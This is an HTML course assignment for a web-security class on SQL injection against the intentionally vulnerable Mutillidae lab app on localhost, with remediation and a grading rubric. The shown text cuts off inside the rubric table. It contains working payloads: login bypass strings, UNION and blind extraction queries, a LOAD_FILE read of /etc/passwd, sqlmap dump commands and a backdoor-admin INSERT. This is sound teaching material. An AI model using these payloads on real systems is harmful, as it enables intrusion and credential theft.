@@ -1,0 +1,808 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CTEC 410 - Assignment 2: SQL Injection Analysis</title>
+    <style>
+        @page {
+            size: letter;
+            margin: 0.75in;
+        }
+        
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            line-height: 1.6;
+            color: #333;
+            max-width: 8.5in;
+            margin: 0 auto;
+            padding: 20px;
+            background: white;
+        }
+        
+        .header {
+            text-align: center;
+            border-bottom: 3px solid #2c3e50;
+            padding-bottom: 20px;
+            margin-bottom: 30px;
+        }
+        
+        h1 {
+            color: #2c3e50;
+            font-size: 24pt;
+            margin-bottom: 10px;
+        }
+        
+        .course-info {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 10px;
+            background: #f8f9fa;
+            padding: 15px;
+            border-radius: 5px;
+            margin: 20px 0;
+        }
+        
+        .course-info div {
+            padding: 5px;
+        }
+        
+        .course-info strong {
+            color: #2c3e50;
+        }
+        
+        h2 {
+            color: #34495e;
+            font-size: 18pt;
+            border-bottom: 2px solid #3498db;
+            padding-bottom: 5px;
+            margin-top: 30px;
+            page-break-after: avoid;
+        }
+        
+        h3 {
+            color: #2c3e50;
+            font-size: 14pt;
+            margin-top: 20px;
+            page-break-after: avoid;
+        }
+        
+        h4 {
+            color: #34495e;
+            font-size: 12pt;
+            margin-top: 15px;
+            page-break-after: avoid;
+        }
+        
+        .objectives {
+            background: #e8f4f8;
+            padding: 15px;
+            border-left: 4px solid #3498db;
+            margin: 20px 0;
+        }
+        
+        .objectives ul {
+            margin: 10px 0;
+        }
+        
+        .warning {
+            background: #fff3cd;
+            border-left: 4px solid #ffc107;
+            padding: 15px;
+            margin: 20px 0;
+        }
+        
+        .danger {
+            background: #f8d7da;
+            border-left: 4px solid #dc3545;
+            padding: 15px;
+            margin: 20px 0;
+        }
+        
+        .success {
+            background: #d4edda;
+            border-left: 4px solid #28a745;
+            padding: 15px;
+            margin: 20px 0;
+        }
+        
+        code {
+            background: #f4f4f4;
+            padding: 2px 6px;
+            border-radius: 3px;
+            font-family: 'Courier New', monospace;
+            font-size: 9pt;
+        }
+        
+        pre {
+            background: #2c3e50;
+            color: #ecf0f1;
+            padding: 15px;
+            border-radius: 5px;
+            overflow-x: auto;
+            page-break-inside: avoid;
+        }
+        
+        pre code {
+            background: transparent;
+            color: #ecf0f1;
+            padding: 0;
+        }
+        
+        table {
+            width: 100%;
+            border-collapse: collapse;
+            margin: 20px 0;
+            page-break-inside: avoid;
+        }
+        
+        th {
+            background: #34495e;
+            color: white;
+            padding: 12px;
+            text-align: left;
+            font-weight: 600;
+        }
+        
+        td {
+            padding: 10px 12px;
+            border: 1px solid #ddd;
+        }
+        
+        tr:nth-child(even) {
+            background: #f8f9fa;
+        }
+        
+        ul, ol {
+            margin: 15px 0;
+            padding-left: 30px;
+        }
+        
+        li {
+            margin: 8px 0;
+        }
+        
+        .section-number {
+            display: inline-block;
+            background: #3498db;
+            color: white;
+            padding: 2px 8px;
+            border-radius: 3px;
+            font-weight: bold;
+            margin-right: 10px;
+        }
+        
+        .button {
+            display: inline-block;
+            background: #3498db;
+            color: white;
+            padding: 10px 20px;
+            text-decoration: none;
+            border-radius: 5px;
+            margin: 20px auto;
+            text-align: center;
+            cursor: pointer;
+            border: none;
+            font-size: 11pt;
+        }
+        
+        .button:hover {
+            background: #2980b9;
+        }
+        
+        .print-button-container {
+            text-align: center;
+            margin: 30px 0;
+            page-break-after: always;
+        }
+        
+        @media print {
+            .button, .print-button-container {
+                display: none;
+            }
+            
+            body {
+                margin: 0;
+                padding: 0;
+            }
+            
+            h2, h3, h4 {
+                page-break-after: avoid;
+            }
+            
+            pre, table, .objectives, .warning {
+                page-break-inside: avoid;
+            }
+        }
+        
+        .rubric-table {
+            font-size: 10pt;
+        }
+        
+        .rubric-table th {
+            background: #2c3e50;
+        }
+        
+        .points {
+            text-align: center;
+            font-weight: bold;
+            color: #3498db;
+        }
+    </style>
+</head>
+<body>
+    <div class="print-button-container">
+        <button class="button" onclick="window.print()">🖨️ Print to PDF (Ctrl+P)</button>
+        <p style="color: #666; font-size: 10pt;">Use your browser's Print function and select "Save as PDF"</p>
+    </div>
+
+    <div class="header">
+        <h1>Assignment #2: SQL Injection Vulnerability<br>Analysis & Remediation</h1>
+    </div>
+
+    <div class="course-info">
+        <div><strong>Course:</strong> CTEC 410 - Web Security</div>
+        <div><strong>Semester:</strong> Spring 2025</div>
+        <div><strong>Points:</strong> 100 points</div>
+        <div><strong>Due Date:</strong> October 8, 2025</div>
+        <div><strong>Format:</strong> Written report (PDF) + Screenshots</div>
+        <div><strong>Duration:</strong> 4-5 Hours</div>
+    </div>
+
+    <div class="objectives">
+        <h3>Learning Objectives</h3>
+        <p>By completing this assignment, you will:</p>
+        <ol>
+            <li>Identify SQL injection vulnerabilities using manual and automated techniques</li>
+            <li>Demonstrate various SQL injection attack methods</li>
+            <li>Analyze the impact of SQL injection vulnerabilities</li>
+            <li>Implement secure coding practices to prevent SQL injection</li>
+            <li>Document findings in a professional security report</li>
+        </ol>
+    </div>
+
+    <h2><span class="section-number">1</span>Prerequisites</h2>
+    <ul>
+        <li>Kali Linux (latest version)</li>
+        <li>Docker and Docker Compose installed</li>
+        <li>Web browser</li>
+        <li>Basic SQL knowledge</li>
+    </ul>
+
+    <h2><span class="section-number">2</span>Part 1: Environment Setup</h2>
+    
+    <div class="danger">
+        <strong>⚠️ IMPORTANT:</strong> Complete this section first before starting the assignment tasks!
+    </div>
+
+    <h3>Updated Installation Instructions</h3>
+    <p>The Mutillidae project has moved to a different Docker setup. Follow these corrected steps:</p>
+
+    <h4>Step 1: Update System and Install Docker</h4>
+    <pre><code>sudo apt update
+sudo apt upgrade -y
+sudo apt install docker.io docker-compose -y
+sudo systemctl enable docker --now
+sudo usermod -aG docker $USER</code></pre>
+    
+    <div class="warning">
+        <strong>Note:</strong> After running the last command, log out and log back in for group changes to take effect.
+    </div>
+
+    <h4>Step 2: Download Mutillidae Docker Compose</h4>
+    <pre><code># Create project directory
+mkdir -p ~/ctec410-assignment2
+cd ~/ctec410-assignment2
+
+# Download the correct docker-compose file
+wget https://raw.githubusercontent.com/webpwnized/mutillidae-docker/master/docker-compose.yml
+
+# Verify the file was downloaded
+ls -la docker-compose.yml</code></pre>
+
+    <h4>Step 3: Start Mutillidae</h4>
+    <pre><code># Start the containers (may take 5-10 minutes first time)
+docker-compose up -d
+
+# Check if containers are running
+docker-compose ps</code></pre>
+
+    <div class="success">
+        <strong>Expected Output:</strong> You should see containers like:
+        <ul>
+            <li>mutillidae-database</li>
+            <li>mutillidae-www</li>
+            <li>mutillidae-ldap</li>
+        </ul>
+    </div>
+
+    <h4>Step 4: Access the Application</h4>
+    <ol>
+        <li>Open your web browser</li>
+        <li>Navigate to: <strong>http://localhost:80</strong> or <strong>http://localhost</strong></li>
+        <li>You should see the Mutillidae II homepage</li>
+    </ol>
+
+    <h4>Step 5: Initialize the Database</h4>
+    <ol>
+        <li>In Mutillidae, click <strong>"Setup/Reset DB"</strong> in the top menu</li>
+        <li>Click <strong>"Setup/Reset Database"</strong></li>
+        <li>Wait for confirmation message</li>
+    </ol>
+
+    <h4>Troubleshooting</h4>
+    <pre><code># If containers won't start:
+docker-compose down
+docker-compose up -d
+
+# View logs:
+docker-compose logs -f
+
+# Restart everything:
+docker-compose restart</code></pre>
+
+    <h2><span class="section-number">3</span>Part 2: Assignment Tasks</h2>
+
+    <h3>Phase 1: Reconnaissance & Vulnerability Discovery (20 points)</h3>
+
+    <h4>Task 1.1: Application Mapping (5 points)</h4>
+    <p>Explore Mutillidae and identify features that interact with the database.</p>
+    
+    <p><strong>Required Documentation:</strong></p>
+    <ul>
+        <li>Screenshot of the main navigation menu</li>
+        <li>List of 5+ pages that accept user input</li>
+        <li>List of URL parameters you observe (e.g., <code>?page=</code>, <code>?id=</code>)</li>
+    </ul>
+
+    <p><strong>Recommended Pages to Test:</strong></p>
+    <ul>
+        <li>Login page</li>
+        <li>User Info (SQL Injection)</li>
+        <li>View Someones Blog</li>
+        <li>DNS Lookup</li>
+        <li>User Poll</li>
+    </ul>
+
+    <h4>Task 1.2: Manual SQL Injection Testing (8 points)</h4>
+    <p>Find <strong>3 different SQL injection vulnerabilities</strong> manually.</p>
+
+    <p><strong>Testing Methodology:</strong></p>
+    <ol>
+        <li><strong>Start with single quote test:</strong> <code>' OR '1'='1</code></li>
+        <li><strong>Test for error messages:</strong> <code>' OR 1=1--</code> or <code>admin' OR '1'='1</code></li>
+        <li><strong>Test numeric inputs:</strong> <code>1 OR 1=1</code> or <code>1' OR '1'='1</code></li>
+    </ol>
+
+    <p><strong>Required Documentation for Each Vulnerability:</strong></p>
+    <ul>
+        <li>Page name and URL</li>
+        <li>Parameter tested (field name or URL parameter)</li>
+        <li>Exact payload used</li>
+        <li>Screenshot showing the SQL error or successful bypass</li>
+        <li>Description of what happened</li>
+    </ul>
+
+    <div class="success">
+        <strong>Example Report Format:</strong>
+        <pre>Vulnerability #1: Login Form Bypass
+- Location: http://localhost/index.php?page=login.php
+- Parameter: username field
+- Payload: admin' OR '1'='1'--
+- Result: Successfully bypassed authentication
+- Screenshot: [attach screenshot]
+- SQL Error Message (if shown): [copy error]</pre>
+    </div>
+
+    <h4>Task 1.3: Automated Testing with SQLMap (7 points)</h4>
+    <p>Use SQLMap to test the same pages.</p>
+
+    <p><strong>Basic SQLMap Commands:</strong></p>
+    <pre><code># Test a specific parameter
+sqlmap -u "http://localhost/index.php?page=user-info.php&username=test&password=test&user-info-php-submit-button=View+Account+Details" -p username --batch --dbs
+
+# Test with POST data
+sqlmap -u "http://localhost/index.php?page=login.php" --data="username=admin&password=test" --batch
+
+# Test with cookies (if needed)
+sqlmap -u "http://localhost/index.php?page=user-info.php" --cookie="PHPSESSID=your-session-id" -p username --batch</code></pre>
+
+    <p><strong>Required Documentation:</strong></p>
+    <ul>
+        <li>Full SQLMap commands used (at least 2 different tests)</li>
+        <li>Screenshot of SQLMap output showing vulnerabilities found</li>
+        <li>Comparison: Which vulnerabilities did SQLMap find that you didn't? Which did you find that SQLMap didn't?</li>
+        <li>Database names discovered</li>
+    </ul>
+
+    <h3>Phase 2: Exploitation & Impact Assessment (25 points)</h3>
+
+    <h4>Task 2.1: Data Extraction (10 points)</h4>
+    <p>Demonstrate <strong>at least 2</strong> of these techniques:</p>
+
+    <p><strong>A) Union-Based Attack:</strong></p>
+    <pre><code># First find the number of columns
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+' UNION SELECT NULL,NULL,NULL--
+(keep adding NULL until error disappears)
+
+# Then extract data
+' UNION SELECT 1,username,password,4,5,6,7 FROM accounts--</code></pre>
+
+    <p><strong>B) Boolean-Based Blind:</strong></p>
+    <pre><code># Test if database responds differently to true/false
+' AND 1=1--  (should work normally)
+' AND 1=2--  (should behave differently)
+
+# Extract data character by character
+' AND SUBSTRING((SELECT password FROM accounts LIMIT 1),1,1)='a'--</code></pre>
+
+    <p><strong>C) Using SQLMap for extraction:</strong></p>
+    <pre><code># List databases
+sqlmap -u "http://localhost/index.php?page=user-info.php&username=test" -p username --batch --dbs
+
+# List tables
+sqlmap -u "http://localhost/index.php?page=user-info.php&username=test" -p username --batch -D mutillidae --tables
+
+# Dump specific table
+sqlmap -u "http://localhost/index.php?page=user-info.php&username=test" -p username --batch -D mutillidae -T accounts --dump</code></pre>
+
+    <p><strong>Required Documentation:</strong></p>
+    <ul>
+        <li>Technique used</li>
+        <li>Payload or SQLMap command</li>
+        <li>Screenshot of extracted data</li>
+        <li>Explanation of how it works</li>
+    </ul>
+
+    <h4>Task 2.2: Database Schema Discovery (8 points)</h4>
+    <p>Extract database structure information.</p>
+
+    <p><strong>Manual Method (using UNION):</strong></p>
+    <pre><code>' UNION SELECT 1,table_name,3,4,5,6,7 FROM information_schema.tables WHERE table_schema=database()--</code></pre>
+
+    <p><strong>SQLMap Method:</strong></p>
+    <pre><code>sqlmap -u "http://localhost/page.php?id=1" --tables --batch
+sqlmap -u "http://localhost/page.php?id=1" -D mutillidae --columns --batch</code></pre>
+
+    <p><strong>Required Documentation:</strong></p>
+    <ul>
+        <li>Database version</li>
+        <li>List of at least 5 tables</li>
+        <li>Column structure of at least 2 tables (e.g., accounts, blogs)</li>
+        <li>Screenshot of extraction process</li>
+    </ul>
+
+    <h4>Task 2.3: Sensitive Data Assessment (7 points)</h4>
+    <p>Identify and extract sensitive information.</p>
+
+    <p><strong>Required Documentation:</strong></p>
+    <ul>
+        <li>Screenshot showing extracted user credentials (usernames/passwords)</li>
+        <li>Screenshot showing other sensitive data (emails, personal info)</li>
+        <li>Impact analysis: Write 1-2 paragraphs explaining:
+            <ul>
+                <li>What types of sensitive data were found?</li>
+                <li>What could an attacker do with this data?</li>
+                <li>What is the business impact? (compliance violations, reputation damage, etc.)</li>
+            </ul>
+        </li>
+    </ul>
+
+    <h3>Phase 3: Advanced Techniques (15 points)</h3>
+
+    <h4>Task 3.1: Privilege Escalation Exploration (5 points)</h4>
+    <p><strong>Test these concepts (documentation only, be careful!):</strong></p>
+
+    <ol>
+        <li>Can you read files?
+            <pre><code>' UNION SELECT 1,LOAD_FILE('/etc/passwd'),3,4,5,6,7--</code></pre>
+        </li>
+        <li>Can you identify database user privileges?
+            <pre><code>sqlmap -u "http://localhost/page.php?id=1" --privileges</code></pre>
+        </li>
+    </ol>
+
+    <p><strong>Required Documentation:</strong></p>
+    <ul>
+        <li>What database user is the application using?</li>
+        <li>What privileges does this user have?</li>
+        <li>Explain the risk if this user has excessive privileges</li>
+    </ul>
+
+    <h4>Task 3.2: Attack Automation (5 points)</h4>
+    <p><strong>Required Documentation:</strong></p>
+    <ul>
+        <li>Show an advanced SQLMap command using at least 3 options</li>
+        <li>Example:
+            <pre><code>sqlmap -u "http://localhost/page.php?id=1" --batch --threads=5 --tamper=space2comment --risk=2 --level=3 --dump -T accounts</code></pre>
+        </li>
+        <li>Explain what each option does</li>
+    </ul>
+
+    <h4>Task 3.3: Persistence Concepts (5 points)</h4>
+    <p><strong>Theory only - explain in your report:</strong></p>
+    <ul>
+        <li>How could an attacker create a new admin account using SQL injection?</li>
+        <li>What is a web shell and how might it be uploaded via SQL injection?</li>
+        <li>Write the theoretical SQL command to create a new admin user (don't execute):
+            <pre><code>INSERT INTO accounts (username, password, is_admin) VALUES ('backdoor', 'password123', 1);</code></pre>
+        </li>
+    </ul>
+
+    <h3>Phase 4: Remediation & Defense (30 points)</h3>
+
+    <h4>Task 4.1: Root Cause Analysis (8 points)</h4>
+    <p><strong>View Mutillidae Source Code:</strong></p>
+    <pre><code># The source code is in the container
+docker exec -it mutillidae-www /bin/bash
+cd /var/www/html
+cat index.php | grep -A 20 "user-info"</code></pre>
+
+    <p>Or access it from GitHub: <a href="https://github.com/webpwnized/mutillidae/tree/master/src">https://github.com/webpwnized/mutillidae/tree/master/src</a></p>
+
+    <p><strong>Required Documentation:</strong></p>
+    <ul>
+        <li>Screenshot or copy of vulnerable code from at least 1 page</li>
+        <li>Highlight the specific line(s) where user input goes directly into SQL</li>
+        <li>Explain why this is vulnerable</li>
+        <li>Show the data flow: User Input → Processing → SQL Query</li>
+    </ul>
+
+    <div class="warning">
+        <strong>Example vulnerable code:</strong>
+        <pre><code>// VULNERABLE CODE
+$query = "SELECT * FROM accounts WHERE username = '" . $_POST['username'] . "'";
+</code></pre>
+    </div>
+
+    <h4>Task 4.2: Secure Code Implementation (10 points)</h4>
+    <p>Rewrite vulnerable code using secure practices.</p>
+
+    <table>
+        <tr>
+            <th>Before (Vulnerable)</th>
+            <th>After (Secure)</th>
+        </tr>
+        <tr>
+            <td>
+                <pre><code>$username = $_POST['username'];
+$query = "SELECT * FROM accounts 
+WHERE username = '$username'";
+$result = mysqli_query($connection, $query);</code></pre>
+            </td>
+            <td>
+                <pre><code>// Using Prepared Statements (PDO)
+$username = $_POST['username'];
+$stmt = $pdo->prepare("SELECT * FROM accounts 
+WHERE username = :username");
+$stmt->bindParam(':username', $username, PDO::PARAM_STR);
+$stmt->execute();</code></pre>
+            </td>
+        </tr>
+    </table>
+
+    <p><strong>Required Documentation:</strong></p>
+    <ul>
+        <li>Show before/after code for at least 2 vulnerabilities</li>
+        <li>Explain what makes the new code secure</li>
+        <li>Add input validation example:
+            <pre><code>// Input validation
+if (!preg_match('/^[a-zA-Z0-9_]{3,20}$/', $username)) {
+    die("Invalid username format");
+}</code></pre>
+        </li>
+    </ul>
+
+    <h4>Task 4.3: Defense-in-Depth Strategy (7 points)</h4>
+    <p>Create a layered security plan:</p>
+
+    <table>
+        <tr>
+            <th>Layer</th>
+            <th>Control</th>
+            <th>Purpose</th>
+            <th>Priority</th>
+        </tr>
+        <tr>
+            <td>Application</td>
+            <td>Parameterized queries</td>
+            <td>Prevent SQL injection at code level</td>
+            <td>High</td>
+        </tr>
+        <tr>
+            <td>Application</td>
+            <td>Input validation</td>
+            <td>Whitelist acceptable inputs</td>
+            <td>High</td>
+        </tr>
+        <tr>
+            <td>Database</td>
+            <td>Least privilege</td>
+            <td>Limit DB user permissions</td>
+            <td>High</td>
+        </tr>
+        <tr>
+            <td>Database</td>
+            <td>Disable dangerous functions</td>
+            <td>Prevent file operations</td>
+            <td>Medium</td>
+        </tr>
+        <tr>
+            <td>Network</td>
+            <td>Web Application Firewall</td>
+            <td>Filter malicious requests</td>
+            <td>Medium</td>
+        </tr>
+        <tr>
+            <td>System</td>
+            <td>Regular updates</td>
+            <td>Patch known vulnerabilities</td>
+            <td>High</td>
+        </tr>
+    </table>
+
+    <p><strong>Required Documentation:</strong></p>
+    <ul>
+        <li>Create a table with 4 columns: Layer | Control | Purpose | Priority</li>
+        <li>Provide at least 2-3 controls per layer</li>
+    </ul>
+
+    <h4>Task 4.4: Testing & Validation (5 points)</h4>
+    <p><strong>Create Test Cases:</strong></p>
+
+    <table>
+        <tr>
+            <th>Test Case</th>
+            <th>Input</th>
+            <th>Expected Result</th>
+            <th>Pass/Fail</th>
+        </tr>
+        <tr>
+            <td>Valid input</td>
+            <td><code>john</code></td>
+            <td>Account details displayed</td>
+            <td></td>
+        </tr>
+        <tr>
+            <td>SQL injection attempt</td>
+            <td><code>' OR '1'='1</code></td>
+            <td>Error or rejection, no bypass</td>
+            <td></td>
+        </tr>
+        <tr>
+            <td>Special characters</td>
+            <td><code>test'; DROP TABLE--</code></td>
+            <td>Sanitized or rejected</td>
+            <td></td>
+        </tr>
+    </table>
+
+    <p><strong>Required Documentation:</strong></p>
+    <ul>
+        <li>At least 5 test cases covering different attack scenarios</li>
+        <li>Explain how you would verify the fix worked</li>
+        <li>Describe regression testing approach</li>
+    </ul>
+
+    <h2><span class="section-number">4</span>Part 3: Professional Report Structure (10 points)</h2>
+
+    <h3>Required Report Sections:</h3>
+
+    <ol>
+        <li><strong>Executive Summary</strong> (1 page)
+            <ul>
+                <li>Brief overview of findings</li>
+                <li>Number of vulnerabilities found</li>
+                <li>Risk level assessment</li>
+                <li>Top recommendations</li>
+            </ul>
+        </li>
+        <li><strong>Technical Findings</strong> (3-5 pages)
+            <ul>
+                <li>Each vulnerability documented with:
+                    <ul>
+                        <li>Severity rating (Critical/High/Medium/Low)</li>
+                        <li>Location and reproduction steps</li>
+                        <li>Screenshot evidence</li>
+                        <li>Potential impact</li>
+                    </ul>
+                </li>
+            </ul>
+        </li>
+        <li><strong>Remediation Recommendations</strong> (2-3 pages)
+            <ul>
+                <li>Prioritized list of fixes</li>
+                <li>Code examples</li>
+                <li>Implementation timeline</li>
+            </ul>
+        </li>
+        <li><strong>Appendices</strong>
+            <ul>
+                <li>All screenshots</li>
+                <li>Full command outputs</li>
+                <li>Code samples</li>
+            </ul>
+        </li>
+    </ol>
+
+    <h3>Report Quality Criteria:</h3>
+
+    <p><strong>Organization (5 points):</strong></p>
+    <ul>
+        <li>Clear section headers</li>
+        <li>Numbered findings</li>
+        <li>Captioned screenshots</li>
+        <li>Reproducible steps</li>
+    </ul>
+
+    <p><strong>Professionalism (5 points):</strong></p>
+    <ul>
+        <li>Proper grammar and spelling</li>
+        <li>Technical accuracy</li>
+        <li>Appropriate for both technical and management audiences</li>
+        <li>Conclusions and recommendations</li>
+    </ul>
+
+    <h2><span class="section-number">5</span>Submission Requirements</h2>
+
+    <p>Submit a single PDF containing:</p>
+    <ol>
+        <li>Cover page with your name and student ID</li>
+        <li>All report sections</li>
+        <li>Screenshots embedded in appropriate sections</li>
+        <li>Appendix with commands and full outputs</li>
+    </ol>
+
+    <p><strong>File naming:</strong> <code>LastName_FirstName_CTEC410_Assignment2.pdf</code></p>
+
+    <h2><span class="section-number">6</span>Grading Rubric</h2>
+
+    <table class="rubric-table">
+        <tr>
+            <th>Category</th>
+            <th>Criteria</th>
+            <th class="points">Points</th>
+        </tr>
+        <tr>
+            <td rowspan="3"><strong>Phase 1: Reconnaissance</strong></td>
+            <td>Application mapping & analysis</td>
+            <td class="points">5</td>
+        </tr>
+        <tr>
+            <td>Manual testing (3 vulnerabilities with evidence)</td>
+            <td class="points">8</td>
+        </tr>
+        <tr>
+            <td>Automated testing (SQLMap commands & comparison)</td>
+            <td class="points">7</td>
+        </tr>
+        <tr>
+            <td colspan="2"><strong>Phase 1 Subtotal</strong></td>
+            <td class="points">20</td>
+        </tr>
+        <tr>
+            <td rowspan="3"><strong>Phase 2: Exploitation</strong></td>
+            <td>Data extraction techniques (union, boolean, time-based)</td>
+            <td class="points">10</td>
+        </tr>
+        <tr>
+            <td>Database schema discovery</td>
+            <td class="points">8</td>
+        </tr>
+        <tr>
+            <td>Sensitive data identification & impact assessment</td>
+            <td class="points">7</td>
+        </tr>
+        <tr>
+            <td colspan="2"><strong>Phase 2 Subtotal</strong></td>
+            <td class="points">25</td>
+        </tr>
+        <tr>
+            <td rowspan="3"><strong>Phase 3: Advanced Techniques</strong></td>
+            <td>Privilege escalation exploration & implications</td>
+            <td class="points">5</td>
+        </tr>
+        <tr>
+            <t
